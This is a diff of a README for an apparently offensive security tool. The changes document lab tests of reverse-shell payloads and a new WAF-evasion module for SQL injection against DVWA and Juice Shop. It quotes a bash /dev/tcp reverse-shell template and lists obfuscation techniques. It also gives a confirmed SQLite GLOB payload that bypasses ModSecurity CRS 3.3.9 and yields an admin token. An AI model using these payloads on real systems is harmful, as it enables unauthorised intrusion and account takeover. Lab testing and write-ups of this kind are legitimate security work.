@@ -14,18 +14,18 @@ Recon → Endpoint Discovery → Port Scanner → Vulnerability Detector → Pay
 Each phase is a standalone module that can also run independently via the CLI.
 
 ## Status
-
-| Phase | Module                  | Status         |
-|-------|--------------------------|----------------|
-| 0     | Foundation                | ✅ Done |
-| 1     | Recon Engine               | ✅ Done |
-| 2     | Port Scanner               | ✅ Done |
-| 3     | Vulnerability Detector     | ✅ Done |
+```
+| Phase | Module                     | Status                          |
+|-------|----------------------------|---------------------------------|
+| 0     | Foundation                 | ✅ Done                         |
+| 1     | Recon Engine               | ✅ Done                         |
+| 2     | Port Scanner               | ✅ Done                         |
+| 3     | Vulnerability Detector     | ✅ Done                         |
 | 3.5   | Endpoint Discovery         | ✅ Done (see limitations below) |
-| 4     | Payload Generator          | ✅ Done |
-| 5     | Report Generator           | ⬜ Not started |
-| 6     | Integration & polish       | ⬜ Not started |
-
+| 4     | Payload Generator          | ✅ Done                         | 
+| 5     | Report Generator           | ✅ Done                         |
+| 6     | Integration & polish       | ⬜ Not started                  |
+```
 ## Phase 1 — Recon Engine
 
 - **Subdomain enumeration**: wordlist brute-force + DNS resolution, multi-threaded via `ThreadPoolExecutor`
@@ -135,7 +135,7 @@ Every language was tested against a real listener, not just checked for correct-
 | python     | localhost                         | confirmed -- live shell caught                  |
 | php        | Metasploitable 2 (host-only net)  | confirmed -- live shell caught                  |
 | perl       | Metasploitable 2 (host-only net)  | confirmed -- live shell caught                  |
-| powershell | --                                | syntax-verified only, no Windows target in lab  |
+| powershell | Win 7 VM                          | confirmed -- live shell caught                  |
 +------------+-----------------------------------+-------------------------------------------------+
 ```
 
@@ -147,6 +147,76 @@ php and perl were deliberately tested against Metasploitable rather than localho
 The bash payload (`bash -i >& /dev/tcp/{lhost}/{lport} 0>&1`) failed with `zsh: no such file or directory: /dev/tcp/...` when pasted directly into a zsh shell -- which matters because **Kali defaults root to zsh**, not bash. `/dev/tcp` net redirection is a bash-specific feature; zsh parses the `>&` redirect itself before `bash -i` ever gets a chance to run, so the payload dies before it even reaches bash.
 
 This isn't a bug in the payload -- the generated string is correct bash syntax. It's a reminder that a generated reverse shell has to be launched *from* a bash process, not just *contain* bash syntax. Fixed for testing by wrapping the payload as `bash -c '...'` (or simply running `bash` first, then pasting the payload inside that subshell). Worth remembering during real engagements too: if a target's default shell isn't bash, a `/dev/tcp`-based payload will silently fail with no obvious clue why, even though `/bin/bash` is present on the system.
+
+## Phase 4.5 — WAF Evasion (WAFEvasionTester)
+
+The WAF Testing section above showed every detector payload getting blocked at anomaly score 18. Phase 4.5 builds a dedicated evasion module (`phantomstrike/vuln/waf_evasion.py`) that takes the existing SQLi payload lists and generates obfuscated variants, then re-tests them against the same ModSecurity + CRS 3.3.9 setup to find what actually changes the outcome.
+
+```bash
+python3 main.py evade --target "http://127.0.0.1/dvwa/vulnerabilities/sqli/" --param id \
+  --cookie "PHPSESSID=xxx; security=low" --extra-params "Submit=Submit"
+```
+
+Results are classified into 4 outcome buckets — not a binary blocked/not-blocked — because a bare HTTP 500 (WAF passed it through, backend errored) is a meaningfully different, weaker signal than a clean 200 (WAF passed it AND backend responded normally):
+
+- `waf_blocked` — HTTP 403, anomaly score crossed threshold 5
+- `landed` — non-403, backend responded normally — the real signal
+- `backend_error` — WAF passed it through (5xx), backend choked — inconclusive
+- `no_response` — request failed at the network layer
+
+### Techniques tested (96 variants total against DVWA + CRS 3.3.9)
+```
+| Technique                                                  | Source                           | Result                                                     |
+|------------------------------------------------------------|----------------------------------|------------------------------------------------------------|
+| Comment-splitting (`OR` → `OR/**/`)                        | SQLI_BOOLEAN_PAIRS + AUTH_BYPASS | Blocked (403)                                              |
+| Case randomization (`OR` → `oR`)                           | SQLI_BOOLEAN_PAIRS + AUTH_BYPASS | Blocked (403)                                              |
+| Whitespace — inline comment (`/**/`)                       | SQLI_BOOLEAN_PAIRS + AUTH_BYPASS | Blocked (403)                                              |
+| Whitespace — tab (`\t`)                                    | SQLI_BOOLEAN_PAIRS + AUTH_BYPASS | Blocked (403)                                              |
+| Whitespace — newline (`\n`)                                | SQLI_BOOLEAN_PAIRS + AUTH_BYPASS | backend_error (self-inflicted SQL syntax break)            |
+| Whitespace — vertical tab (`\x0B`)                         | SQLI_BOOLEAN_PAIRS + AUTH_BYPASS | Blocked (403) — CVE-2020-22669 confirmed patched in 3.3.9  |
+| MySQL versioned comments (`/*!50000OR*/`)                  | SQLI_BOOLEAN_PAIRS + AUTH_BYPASS | Blocked (403)                                              |
+| HTTP Parameter Pollution (duplicate param, both orderings) | SQLI_BOOLEAN_PAIRS + AUTH_BYPASS | Blocked (403)                                              |
+| Double URL-encoding (`'` → `%2527`)                        | SQLI_BOOLEAN_PAIRS + AUTH_BYPASS | Blocked (403)                                              |
+| Overlong UTF-8 quote (`'` → `%C0%A7`)                      | SQLI_BOOLEAN_PAIRS + AUTH_BYPASS | **WAF score 0** — detection gap (see below)                |
+```
+### Finding 1 — Overlong UTF-8 encoding: real detection gap, no working exploit
+
+`overlong_utf8_quote` (replacing `'` with its invalid 2-byte overlong UTF-8 encoding `%C0%A7`) produced 3 non-403 responses when sent as GET query-string parameters against DVWA. Checking the ModSecurity audit log confirmed `SecAuditLogParts` includes the `H` section (matched rules + anomaly score) — its complete absence from these 3 transactions means **anomaly score = 0**, not a near-miss under threshold 5. libinjection and every 942xxx pattern rule were completely blind to this encoding on GET params.
+
+However, manual verification showed no working exploit: response bodies were identical to a normal `id=1` baseline (one row, not all users), confirming PHP/mysqli never decoded `%C0%A7` back into a functional `'`. The injection string never broke out of its quoted SQL context. **Root cause**: PHP's `$_GET` does one URL-decode pass and stops — it never normalizes overlong UTF-8 bytes. WAF-layer gap confirmed; end-to-end chain broken at the backend.
+
+When the same technique was retested against Juice Shop's JSON POST endpoint (raw `\xc0\xa7` bytes embedded in the JSON body rather than URL-encoded), the result changed: libinjection caught the raw bytes as fingerprint `s61c` and scored CRITICAL (5), triggering a 403. The same technique produces anomaly score 0 against URL-decoded GET params and anomaly score 5 against raw bytes in a JSON body — different processing pipelines, different normalization behavior, different outcome.
+
+### Finding 2 — SQLite GLOB operator: confirmed full end-to-end bypass
+
+After exhausting string-obfuscation techniques, the evasion approach shifted to attacking **libinjection's fingerprint coverage** rather than CRS's transformation pipeline. libinjection uses a finite database of known SQLi fingerprints — if a payload generates a fingerprint not in that database, it scores 0 on rule 942100 regardless of how obvious the SQL looks to a human reader.
+
+Testing SQLite-specific operators against Juice Shop's `/rest/user/login` (JSON POST, Node.js + Sequelize + SQLite backend, proxied through Apache + ModSecurity + CRS 3.3.9):
+
+Payload: ' OR email GLOB '*'--
+
+
+**Result: confirmed full end-to-end bypass.**
+
+- **WAF**: only rule `920350` fired (numeric IP in `Host:` header — fires on every `127.0.0.1` request regardless of payload, contributes WARNING score 3). Zero 942xxx SQLi rules fired. libinjection never recognized `GLOB` as a SQLi-shaped token. **Total anomaly score: 3** (below threshold 5, entirely from an unrelated protocol rule).
+- **Backend**: SQLite executed `SELECT ... WHERE email='' OR email GLOB '*'--`, which matched every row. Sequelize returned the first user. Juice Shop issued a real JWT auth token for `admin@juice-sh.op`.
+
+This is a genuine, confirmed finding — not a near-miss, not a WAF-layer-only gap. Both halves of the chain verified independently: the WAF audit log shows no SQLi rule match, and the response body contains a real auth token.
+
+**Why GLOB works where OR 1=1 doesn't**: `GLOB` is a SQLite-specific operator (case-sensitive pattern matching, similar to `LIKE` but using Unix glob syntax). It doesn't appear in libinjection's fingerprint database because it's not valid SQL in MySQL, PostgreSQL, or MSSQL — only SQLite. CRS's pattern-matching rules (942xxx) similarly don't match `GLOB` as a keyword. The payload is invisible to both detection layers simultaneously.
+
+**What this finding means for real engagements**: a WAF bypass is only useful if the backend executes it. This one does. The specific conditions required are: SQLite backend (common in Node.js applications — Sequelize defaults to SQLite in many configurations), a login endpoint with a quoted string injection point, and CRS at paranoia level 1 (the default). All three were present in the Juice Shop setup. Against a MySQL or PostgreSQL backend, `GLOB` would produce a syntax error and the chain would break at the backend — the technique is SQLite-specific, not a universal bypass.
+
+### CVE-documented technique confirmed patched
+
+Vertical tab (`\x0B`) as a whitespace substitute was grounded in CVE-2020-22669 / CRS GitHub issue #1727, which documented a real bypass against CRS 3.2.0 using this exact character. Against CRS 3.3.9, it was blocked cleanly at 403. This is a citable "confirmed patched" result — not just assumed.
+
+### What this evasion phase does and doesn't prove
+
+Testing 96 variants across 7 technique classes against one specific CRS version (3.3.9) at paranoia level 1 proves something real about CRS's coverage for these technique families — not about WAF evasion in general. A commercial WAF (Cloudflare, Akamai, F5) may have entirely different blind spots. The GLOB bypass is real and specific: it works because libinjection's fingerprint database doesn't include SQLite-only operators, not because CRS is generally weak. Targeting a different backend dialect would require a different technique.
+
+## Phase 5 
+Added Report generator with dynamic executive summary
 
 ## Usage
 
@@ -182,6 +252,17 @@ python3 main.py payload --type reverse_shell --lhost 10.0.0.5 --lport 4444 --lan
 
 # Report generation (Phase 5, not yet implemented)
 python3 main.py report --target example.com
+
+# Generate a report for any target
+python3 main.py report --target http://127.0.0.1/dvwa/vulnerabilities/sqli/
+
+# With a custom output path
+python3 main.py report --target http://127.0.0.1/dvwa/ --output custom_report.pdf
+
+# The report generator will automatically load:
+# - output/recon_<target>.json (if available)
+# - output/scan_<target>.json (if available)
+# - output/vuln_<sanitized_target>.json (required)
 ```
 
 ## Setup
